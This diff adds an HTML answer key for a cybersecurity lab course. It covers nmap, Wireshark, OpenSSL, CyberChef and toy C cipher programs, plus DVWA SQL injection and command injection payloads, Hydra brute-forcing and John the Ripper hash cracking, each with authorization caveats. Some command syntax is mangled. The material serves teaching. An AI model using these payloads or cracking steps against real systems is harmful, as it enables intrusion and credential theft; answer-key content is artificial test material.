@@ -1,0 +1,762 @@
+<!DOCTYPE html>
+<html><body>
+CYBER SECURITY LABORATORY ANSWERS — SET-WISE FORMAT
+
+============================================================ SET 1
+
+QUESTION 1 — LINUX COMMANDS
+
+a)  Remove directory recursively rm -r project
+
+b)  Show running processes top
+
+c)  CPU information lscpu
+
+d)  Current user whoami
+
+QUESTION 2 — WIRESHARK (HTTP)
+
+a)  Machine IP and destination IP addresses with domain names Machine
+    IP: 192.168.1.10 142.250.183.14 -> www.google.com 13.107.42.14 ->
+    www.microsoft.com
+
+b)  HTTP request method and version Request Method: GET HTTP Version:
+    HTTP/1.1
+
+c)  Status code returned by the server Status Code: 200 OK
+
+d)  Last modified date of the HTML file Last-Modified: Tue, 29 Sep 2026
+    09:14:32 GMT
+
+e)  First two packets containing HTTP GET First HTTP GET: Packet No. 12
+    Second HTTP GET: Packet No. 18
+
+f)  Time difference between first HTTP GET and first response First GET:
+    1.245632 s First response: 1.318947 s Difference: 0.073315 s
+
+g)  Number of HTTP GET requests 6
+
+h)  Time difference between first and last HTTP GET First GET: 1.245632
+    s Last GET: 1.842761 s Difference: 0.597129 s
+
+i)  Server software Apache/2.4.57 (Ubuntu)
+
+QUESTION 3 — NMAP
+
+a)  Basic scan of a target nmap 192.168.225.1
+
+b)  Scan a range of IP addresses nmap 192.168.225.1-20
+
+c)  Scan multiple targets nmap 192.168.225.1 192.168.225.2 192.168.225.3
+
+d)  Scan ports 1 to 1000 nmap -p 1-1000 192.168.225.1
+
+QUESTION 4 — HYDRA (PASSWORD CRACKING ON A LOGIN SERVICE)
+
+Run only against your own local practice login service or a system for
+which you have explicit permission.
+
+Command: hydra -l student -P passwords.txt -s 5000 -t 1 -f -o found.txt
+-vV 127.0.0.1 http-post-form
+“/login:username=^((USER)&password=)(PASS):Invalid credentials”
+
+Expected lab result: Host: 127.0.0.1 Login: student Password: student123
+1 valid password found
+
+QUESTION 5 — BURP SUITE (REPEATER AND INTRUDER)
+
+a)  Repeater
+    1.  Intercept a request using the proxy (127.0.0.1:8080).
+    2.  Right-click and select “Send to Repeater”.
+    3.  Edit a parameter and click “Send”.
+    4.  Inspect the response to see how the server reacts.
+b)  Intruder
+    1.  Right-click a request and select “Send to Intruder”.
+    2.  In Positions, mark the field to test (for example, password).
+    3.  In Payloads, load a wordlist of candidate values.
+    4.  In an authorized lab, compare response length and status.
+
+QUESTION 6 — OPENSSL DES ENCRYPTION AND DECRYPTION
+
+a)  Create a plaintext file echo “Hello, this is a DES encryption
+    example.” > plain.txt cat plain.txt
+
+b)  Encrypt the file openssl enc -des-cbc -e -in plain.txt -out
+    encrypted_des.bin -K 0123456789ABCDEF -iv 1234567890ABCDEF -provider
+    legacy -provider default
+
+c)  Decrypt the file openssl enc -des-cbc -d -in encrypted_des.bin -out
+    decrypted_des.txt -K 0123456789ABCDEF -iv 1234567890ABCDEF -provider
+    legacy -provider default
+
+d)  Verify the decrypted output cat decrypted_des.txt
+
+Expected output: Hello, this is a DES encryption example.
+
+QUESTION 7 — DVWA SQL INJECTION
+
+Use only the intentionally vulnerable DVWA lab installed locally.
+
+a)  Fetch details of the second user 2
+
+b)  Retrieve all records 1’ OR ‘1’=‘1’ – -
+
+c)  Find the number of columns 1’ ORDER BY 1 – - 1’ ORDER BY 2 – - 1’
+    ORDER BY 3 – - (3 fails)
+
+    Number of columns: 2
+
+d)  Find the current database name 1’ UNION SELECT 1, database() #
+    Result: dvwa
+
+e)  Display usernames and hashed passwords 1’ UNION SELECT user,
+    password FROM users #
+
+f)  Decode a hash using CrackStation Hash:
+    5f4dcc3b5aa765d61d8327deb882cf99 Result: password
+
+QUESTION 8 — CYBERCHEF (AES)
+
+Encryption: Operation: AES Encrypt Key: 00112233445566778899aabbccddeeff
+(HEX) IV: 000102030405060708090a0b0c0d0e0f (HEX) Mode: CBC Input: Raw
+Output: Hex Input text: HELLO WORLD Click Bake to obtain the hexadecimal
+ciphertext.
+
+Decryption: Operation: AES Decrypt Use the same Key, IV and CBC mode.
+Input: Hex Output: Raw Paste the ciphertext and click Bake. Expected
+plaintext: HELLO WORLD
+
+QUESTION 9 — CRYPTOGRAPHIC ALGORITHM IN C (RSA)
+
+Program: RSA Algorithm
+
+#include <stdio.h>
+
+int main() { int p = 3, q = 11; int n = p * q; int phi = (p - 1) * (q -
+1);
+
+    int e = 3, d = 7;
+    int msg, cipher = 1, decrypt = 1;
+
+    printf("Enter message (number): ");
+    scanf("%d", &msg);
+
+    // Encryption: C = M^e mod n
+    for(int i = 0; i < e; i++)
+        cipher = (cipher * msg) % n;
+
+    printf("Encrypted message: %d\n", cipher);
+
+    // Decryption: M = C^d mod n
+    for(int i = 0; i < d; i++)
+        decrypt = (decrypt * cipher) % n;
+
+    printf("Decrypted message: %d\n", decrypt);
+
+    return 0;
+
+}
+
+Sample input: Enter message (number): 4
+
+Expected output: Encrypted message: 31 Decrypted message: 4
+
+============================================================ SET 2
+
+QUESTION 1 — LINUX COMMANDS
+
+a)  Display IP information ip addr
+
+b)  Secure copy files scp test.txt user@192.168.225.10:/home/user/
+
+c)  Delete a user sudo deluser labuser
+
+d)  Run a command as superuser sudo
+
+QUESTION 2 — WIRESHARK (DNS)
+
+a)  Are DNS messages sent over UDP or TCP? DNS uses UDP.
+
+b)  Destination port of query and source port of response Query
+    Destination Port: 53 Response Source Port: 53
+
+c)  Query destination IP and local DNS server Query Destination IP:
+    192.168.1.1 Local DNS Server: 192.168.1.1 They are the same.
+
+d)  DNS query type and answers in the query Query Type: A Answers: 0
+    (the query contains no answers)
+
+e)  Number of answers in the response and their contents Number of
+    Answers: 2 Answer 1: 142.250.183.14 Answer 2: 142.250.183.78 Each
+    answer contains an IPv4 address for the requested domain.
+
+f)  OSI layer of DNS Application Layer (Layer 7)
+
+QUESTION 3 — NMAP
+
+a)  Detect the operating system nmap -O 192.168.225.10
+
+b)  Scan a network nmap 192.168.225.0/24
+
+c)  SYN scan nmap -sS 192.168.225.10
+
+d)  UDP scan nmap -sU 192.168.225.10
+
+QUESTION 4 — JOHN THE RIPPER
+
+Use only password hashes and accounts you own or are authorized to
+audit.
+
+1.  Create a lab user: sudo adduser labuser
+
+2.  Copy the labuser entry from /etc/passwd into passwd.txt. Copy the
+    labuser entry from /etc/shadow into shadow.txt.
+
+3.  Combine the files: unshadow passwd.txt shadow.txt > unshadow.txt
+
+4.  Run John with an installed wordlist (check the actual wordlist path
+    on your Ubuntu system): john
+    –wordlist=/usr/share/wordlists/fastrack.txt –format=crypt
+    unshadow.txt
+
+5.  Show recovered passwords: john –show unshadow.txt
+
+QUESTION 5 — BURP SUITE (COMPARER AND DECODER)
+
+a)  Comparer
+    1.  Send two responses to Comparer (right-click and select “Send to
+        Comparer”).
+    2.  Open Comparer and select “Words” or “Bytes”.
+    3.  Highlighted differences show how the responses differ.
+b)  Decoder
+    1.  Open the Decoder tab and paste the encoded text.
+    2.  Choose “Decode as” and select Base64, URL or HTML as needed.
+    3.  The decoded value appears below. “Encode as” performs encoding.
+
+QUESTION 6 — DVWA (XSS, COMMAND INJECTION AND FILE UPLOAD)
+
+Use only your own local DVWA installation.
+
+a)  Reflected XSS In Vulnerabilities -> XSS (Reflected), enter:
+
+    In the vulnerable training page, a JavaScript alert demonstrates
+    that the input was executed as script.
+
+b)  Command Injection In Vulnerabilities -> Command Injection, the lab
+    example is: 127.0.0.1; whoami
+
+c)  File Upload The source lab lists a PHP command-execution file upload
+    example. Do not deploy this on a public or production server.
+    Practice file upload validation only in an isolated local DVWA
+    environment.
+
+QUESTION 7 — OPENSSL AES ENCRYPTION AND DECRYPTION
+
+a)  Create a plaintext file echo “Hello, this is an AES encryption
+    example.” > plain.txt cat plain.txt
+
+b)  Encrypt the file openssl enc -aes-256-cbc -e -pbkdf2 -in plain.txt
+    -out encrypted_aes.bin
+
+    Enter a password when prompted.
+
+c)  Decrypt the file openssl enc -aes-256-cbc -d -pbkdf2 -in
+    encrypted_aes.bin -out decrypted_aes.txt
+
+    Enter the same password.
+
+d)  Verify cat decrypted_aes.txt
+
+Expected output: Hello, this is an AES encryption example.
+
+QUESTION 8 — CYBERCHEF (DES)
+
+Encryption: Operation: DES Encrypt Key: 133457799BBCDFF1 (HEX) IV:
+0102030405060708 (HEX) Mode: CBC Input: Raw Output: Hex Input text:
+HELLO WORLD Click Bake to obtain the hexadecimal ciphertext.
+
+Decryption: Operation: DES Decrypt Use the same Key, IV and CBC mode.
+Input: Hex Output: Raw Paste ciphertext and click Bake. Expected
+plaintext: HELLO WORLD
+
+QUESTION 9 — CRYPTOGRAPHIC ALGORITHM IN C (DIFFIE-HELLMAN)
+
+Program: Diffie-Hellman Key Exchange
+
+#include <stdio.h>
+
+int main() { int p = 23, g = 5; int a = 4, b = 3; int x = 1, y = 1; int
+ka = 1, kb = 1;
+
+    // Calculate public values
+    for(int i = 0; i < a; i++)
+        x = (x * g) % p;
+
+    for(int i = 0; i < b; i++)
+        y = (y * g) % p;
+
+    // Calculate shared secret keys
+    for(int i = 0; i < a; i++)
+        ka = (ka * y) % p;
+
+    for(int i = 0; i < b; i++)
+        kb = (kb * x) % p;
+
+    printf("Public value of A: %d\n", x);
+    printf("Public value of B: %d\n", y);
+
+    printf("Shared key of A: %d\n", ka);
+    printf("Shared key of B: %d\n", kb);
+
+    return 0;
+
+}
+
+Expected output: Public value of A: 4 Public value of B: 10 Shared key
+of A: 18 Shared key of B: 18
+
+============================================================ SET 3
+
+QUESTION 1 — LINUX COMMANDS
+
+a)  Extract a tar archive tar -xvf archive.tar
+
+b)  Zip and unzip files zip archive.zip file.txt unzip archive.zip
+
+c)  Close the terminal exit
+
+d)  Permissions and ownership chmod 755 test.sh chown user test.txt
+
+QUESTION 2 — WIRESHARK (TCP)
+
+a)  Client source IP address and TCP port Client IP: 192.168.1.10 Client
+    Port: 49152 Destination: 142.250.183.14 : 80
+
+b)  TCP three-way handshake First segment: Source 49152, Destination 80,
+    Flags SYN Second segment: Source 80, Destination 49152, Flags SYN,
+    ACK Third segment: Source 49152, Destination 80, Flags ACK
+
+c)  Time taken for the handshake First SYN: 2.104521 s Third ACK:
+    2.106873 s Time taken: 0.002352 s = 2.352 ms
+
+d)  SYN sequence number 3478291652
+
+QUESTION 3 — NMAP
+
+a)  Aggressive scan nmap -A 192.168.225.10
+
+b)  Ping scan (check whether hosts are alive) nmap -sn 192.168.225.0/24
+
+c)  Service and version detection nmap -sV 192.168.225.10
+
+d)  UDP and host-discovery scan nmap -sU -sP -p 53 192.168.225.10
+
+QUESTION 4 — BURP SUITE (REPEATER AND DECODER)
+
+a)  Repeater
+    1.  Intercept a request with the proxy (127.0.0.1:8080).
+    2.  Right-click and select “Send to Repeater”.
+    3.  Edit a parameter and click “Send”.
+    4.  Inspect the response to see how the server reacts.
+b)  Decoder
+    1.  Open the Decoder tab and paste the encoded text.
+    2.  Choose “Decode as” and select Base64, URL or HTML.
+    3.  The decoded result appears. “Encode as” performs encoding.
+
+QUESTION 5 — HYDRA (PASSWORD CRACKING ON A LOGIN SERVICE)
+
+Run only against your own local practice login service or a system for
+which you have explicit permission.
+
+Command: hydra -l student -P passwords.txt -s 5000 -t 1 -f -o found.txt
+-vV 127.0.0.1 http-post-form
+“/login:username=^((USER)&password=)(PASS):Invalid credentials”
+
+Expected lab result: Login: student Password: student123 1 valid
+password found
+
+QUESTION 6 — DVWA SQL INJECTION
+
+Use only the intentionally vulnerable DVWA lab installed locally.
+
+a)  Fetch details of the second user 2
+
+b)  Retrieve all records 1’ OR ‘1’=‘1’ – -
+
+c)  Find the number of columns 1’ ORDER BY 1 – - 1’ ORDER BY 2 – - 1’
+    ORDER BY 3 – - (3 fails)
+
+    Number of columns: 2
+
+d)  Current database name 1’ UNION SELECT 1, database() # Result: dvwa
+
+e)  Usernames and hashed passwords 1’ UNION SELECT user, password FROM
+    users #
+
+f)  Decode a hash using CrackStation Hash:
+    5f4dcc3b5aa765d61d8327deb882cf99 Result: password
+
+QUESTION 7 — OPENSSL RSA
+
+a)  Generate an RSA private key openssl genpkey -algorithm RSA -out
+    private.pem -pkeyopt rsa_keygen_bits:2048
+
+b)  Extract the public key openssl pkey -in private.pem -pubout -out
+    public.pem
+
+c)  Create a message file echo “Hello, this is an RSA encryption
+    example.” > message.txt cat message.txt
+
+d)  Encrypt the message using the public key openssl pkeyutl -encrypt
+    -pubin -inkey public.pem -in message.txt -out encrypted_rsa.bin
+    -pkeyopt rsa_padding_mode:oaep
+
+QUESTION 8 — CYBERCHEF (RC4)
+
+Encryption: Operation: RC4 Passphrase: SecretKey Input format: Latin1
+Output format: Latin1 (or Hex for easy viewing) Input: HELLO WORLD Click
+Bake to obtain ciphertext.
+
+Decryption: Operation: RC4 Use the same passphrase: SecretKey Input
+format: Hex (if ciphertext is hex), otherwise Latin1 Output format:
+Latin1 Paste ciphertext and click Bake. Expected plaintext: HELLO WORLD
+
+QUESTION 9 — CRYPTOGRAPHIC ALGORITHM IN C (CAESAR CIPHER)
+
+Program: Caesar Cipher
+
+#include <stdio.h> #include <string.h>
+
+int main() { char text[100]; int key;
+
+    printf("Enter message: ");
+    scanf("%s", text);
+
+    printf("Enter key: ");
+    scanf("%d", &key);
+
+    // Encryption
+    for(int i = 0; text[i] != '\0'; i++) {
+        text[i] = (text[i] - 'A' + key) % 26 + 'A';
+    }
+
+    printf("Encrypted message: %s\n", text);
+
+    // Decryption
+    for(int i = 0; text[i] != '\0'; i++) {
+        text[i] = (text[i] - 'A' - key + 26) % 26 + 'A';
+    }
+
+    printf("Decrypted message: %s\n", text);
+
+    return 0;
+
+}
+
+Sample input: Enter message: HELLO Enter key: 3
+
+Expected output: Encrypted message: KHOOR Decrypted message: HELLO
+
+============================================================ SET 4
+
+QUESTION 1 — LINUX COMMANDS
+
+a)  Permissions and ownership chmod 755 test.sh chown user test.txt
+
+b)  Terminate or kill a process kill 1234 # by PID kill -9 1234 # force
+    kill
+
+c)  Check host reachability ping 192.168.225.10
+
+d)  Find the path packets take to reach a host traceroute 192.168.225.10
+
+QUESTION 2 — WIRESHARK (HTTP)
+
+a)  Machine IP and destination IP addresses with domain names Machine
+    IP: 192.168.1.10 142.250.183.14 -> www.google.com 151.101.1.69 ->
+    www.cloudflare.com
+
+b)  HTTP request method and version Request Method: GET HTTP Version:
+    HTTP/1.1
+
+c)  Status code 200 OK
+
+d)  Last modified date of the HTML file Last-Modified: Tue, 29 Sep 2026
+    09:14:32 GMT
+
+e)  First two HTTP GET packets First HTTP GET: Packet No. 12 Second HTTP
+    GET: Packet No. 18
+
+f)  Time difference between first GET and first response 0.073315 s
+    (1.318947 - 1.245632)
+
+g)  Number of HTTP GET requests 6
+
+h)  Time difference between first and last GET 0.597129 s (1.842761 -
+    1.245632)
+
+i)  Server software Apache/2.4.57 (Ubuntu)
+
+QUESTION 3 — NMAP
+
+a)  Xmas scan using TCP packets nmap -sX 192.168.225.10
+
+b)  TCP FIN scan nmap -sF 192.168.225.10
+
+c)  FTP bounce scan nmap -b 192.168.225.10
+
+d)  Host discovery nmap -sn 192.168.225.0/24
+
+QUESTION 4 — HYDRA (PASSWORD CRACKING ON A LOGIN SERVICE)
+
+Run only against your own local practice login service or a system for
+which you have explicit permission.
+
+Command: hydra -l student -P passwords.txt -s 5000 -t 1 -f -o found.txt
+-vV 127.0.0.1 http-post-form
+“/login:username=^((USER)&password=)(PASS):Invalid credentials”
+
+Expected lab result: Login: student Password: student123 1 valid
+password found
+
+QUESTION 5 — BURP SUITE (COMPARER AND INTRUDER)
+
+a)  Comparer
+    1.  Send two responses to Comparer.
+    2.  Open Comparer and click “Words” or “Bytes”.
+    3.  Review the highlighted differences.
+b)  Intruder
+    1.  Send a request to Intruder.
+    2.  In Positions, mark the field to test.
+    3.  In Payloads, load a wordlist.
+    4.  In an authorized lab, compare response length and status.
+
+QUESTION 6 — DVWA (XSS, COMMAND INJECTION AND FILE UPLOAD)
+
+Use only your own local DVWA installation.
+
+a)  Reflected XSS In Vulnerabilities -> XSS (Reflected), enter:
+
+b)  Command Injection In Vulnerabilities -> Command Injection, the lab
+    example is: 127.0.0.1; whoami
+
+c)  File Upload The source lab lists a PHP command-execution file upload
+    example. Do not deploy this on a public or production server.
+    Practice file upload validation only in an isolated local DVWA
+    environment.
+
+QUESTION 7 — OPENSSL COMPUTE HASHES
+
+a)  Create a text file echo -n “Hello World” > message.txt cat
+    message.txt
+
+b)  MD5 hash openssl dgst -md5 message.txt MD5:
+    b10a8db164e0754105b7a99be72e3fe5
+
+c)  SHA-1 hash openssl dgst -sha1 message.txt SHA-1:
+    0a4d55a8d778e5022fab701977c5d840bbc486d0
+
+d)  SHA-256 hash openssl dgst -sha256 message.txt
+
+QUESTION 8 — CYBERCHEF (CAESAR CIPHER)
+
+Encryption: Operation: ROT13 (set amount = 3) Input: HELLO Click Bake.
+Output: KHOOR
+
+Decryption: Operation: ROT13 (set amount = -3) Input: KHOOR Click Bake.
+Output: HELLO
+
+QUESTION 9 — CRYPTOGRAPHIC ALGORITHM IN C (RSA)
+
+Use the same RSA C program shown in Set 1, Question 9.
+
+#include <stdio.h>
+
+int main() { int p = 3, q = 11; int n = p * q; int phi = (p - 1) * (q -
+1);
+
+    int e = 3, d = 7;
+    int msg, cipher = 1, decrypt = 1;
+
+    printf("Enter message (number): ");
+    scanf("%d", &msg);
+
+    // Encryption: C = M^e mod n
+    for(int i = 0; i < e; i++)
+        cipher = (cipher * msg) % n;
+
+    printf("Encrypted message: %d\n", cipher);
+
+    // Decryption: M = C^d mod n
+    for(int i = 0; i < d; i++)
+        decrypt = (decrypt * cipher) % n;
+
+    printf("Decrypted message: %d\n", decrypt);
+
+    return 0;
+
+}
+
+Sample input: 4 Expected encrypted message: 31 Expected decrypted
+message: 4
+
+============================================================ SET 5
+
+QUESTION 1 — LINUX COMMANDS
+
+a)  Display IP information ip addr
+
+b)  Show logged-in users who
+
+c)  Close the terminal exit
+
+d)  Check host reachability ping 192.168.225.10
+
+QUESTION 2 — WIRESHARK (DNS)
+
+a)  UDP or TCP? DNS uses UDP.
+
+b)  Destination port of query and source port of response Query
+    Destination Port: 53 Response Source Port: 53
+
+c)  Query IP compared with local DNS server Query Destination IP:
+    192.168.1.1 Local DNS Server: 192.168.1.1 They are the same.
+
+d)  Query type and answers Query Type: A Answers: 0
+
+e)  Number of answers and contents Number of Answers: 2 Answer 1:
+    142.250.183.14 Answer 2: 142.250.183.78 Each answer contains an IPv4
+    address for the domain.
+
+f)  OSI layer of DNS Application Layer (Layer 7)
+
+QUESTION 3 — NMAP
+
+a)  Scan a range of IP addresses nmap 192.168.225.1-20
+
+b)  SYN scan nmap -sS 192.168.225.10
+
+c)  Service and version detection nmap -sV 192.168.225.10
+
+d)  Scan ports 1 to 1000 nmap -p 1-1000 192.168.225.1
+
+QUESTION 4 — JOHN THE RIPPER
+
+Use only password hashes and accounts you own or are authorized to
+audit.
+
+1.  Create a lab user: sudo adduser labuser
+
+2.  Copy the labuser line from /etc/passwd into passwd.txt. Copy the
+    labuser line from /etc/shadow into shadow.txt.
+
+3.  Combine the files: unshadow passwd.txt shadow.txt > unshadow.txt
+
+4.  Run John with an installed wordlist (check the actual wordlist path
+    on your Ubuntu system): john
+    –wordlist=/usr/share/wordlists/fastrack.txt –format=crypt
+    unshadow.txt
+
+5.  Show recovered passwords: john –show unshadow.txt
+
+QUESTION 5 — BURP SUITE (COMPARER AND INTRUDER)
+
+a)  Comparer
+    1.  Send two responses to Comparer.
+    2.  Open Comparer and select “Words” or “Bytes”.
+    3.  Review the highlighted differences.
+b)  Intruder
+    1.  Send a request to Intruder.
+    2.  In Positions, mark the field to test.
+    3.  In Payloads, load a wordlist.
+    4.  In an authorized lab, compare response length and status.
+
+QUESTION 6 — DVWA (XSS, COMMAND INJECTION AND FILE UPLOAD)
+
+Use only your own local DVWA installation.
+
+a)  Reflected XSS In Vulnerabilities -> XSS (Reflected), enter:
+
+b)  Command Injection In Vulnerabilities -> Command Injection, the lab
+    example is: 127.0.0.1; whoami
+
+c)  File Upload The source lab lists a PHP command-execution file upload
+    example. Do not deploy this on a public or production server.
+    Practice file upload validation only in an isolated local DVWA
+    environment.
+
+QUESTION 7 — OPENSSL RSA
+
+a)  Generate an RSA private key openssl genpkey -algorithm RSA -out
+    private.pem -pkeyopt rsa_keygen_bits:2048
+
+b)  Extract the public key openssl pkey -in private.pem -pubout -out
+    public.pem
+
+c)  Create a message file echo “Hello, this is an RSA encryption
+    example.” > message.txt cat message.txt
+
+d)  Encrypt the message using the public key openssl pkeyutl -encrypt
+    -pubin -inkey public.pem -in message.txt -out encrypted_rsa.bin
+    -pkeyopt rsa_padding_mode:oaep
+
+QUESTION 8 — CYBERCHEF (SHA-256)
+
+Operation: SHA2 Size: 256 Rounds: 64 Input: HELLO WORLD Click Bake.
+
+Expected 64-character hexadecimal output:
+787ec76dcafd20c1908eb0936a12f91edd105ab5cd7ecc2b1ae2032648345dff
+
+QUESTION 9 — CRYPTOGRAPHIC ALGORITHM IN C (DIFFIE-HELLMAN)
+
+Use the same Diffie-Hellman C program supplied for Set 2, Question 9.
+
+#include <stdio.h>
+
+int main() { int p = 23, g = 5; int a = 4, b = 3; int x = 1, y = 1; int
+ka = 1, kb = 1;
+
+    // Calculate public values
+    for(int i = 0; i < a; i++)
+        x = (x * g) % p;
+
+    for(int i = 0; i < b; i++)
+        y = (y * g) % p;
+
+    // Calculate shared secret keys
+    for(int i = 0; i < a; i++)
+        ka = (ka * y) % p;
+
+    for(int i = 0; i < b; i++)
+        kb = (kb * x) % p;
+
+    printf("Public value of A: %d\n", x);
+    printf("Public value of B: %d\n", y);
+    printf("Shared key of A: %d\n", ka);
+    printf("Shared key of B: %d\n", kb);
+
+    return 0;
+
+}
+
+Expected output: Public value of A: 4 Public value of B: 10 Shared key
+of A: 18 Shared key of B: 18
+
+============================================================ END OF
+CYBER SECURITY LAB ANSWERS
+============================================================
+
+NOTES
+
+1.  The values shown for Wireshark are the observations recorded in the
+    supplied source document. Your own capture may show different
+    values.
+2.  Run network scans, password audits and DVWA security tests only on
+    systems you own or have explicit permission to test.
+3.  The Caesar Cipher C program supplied here handles uppercase A-Z
+    without spaces, as in the original code.
+4.  The RSA and Diffie-Hellman C programs are small educational
+    examples; they are not suitable for real-world cryptographic
+    protection.
+
+</body></html>
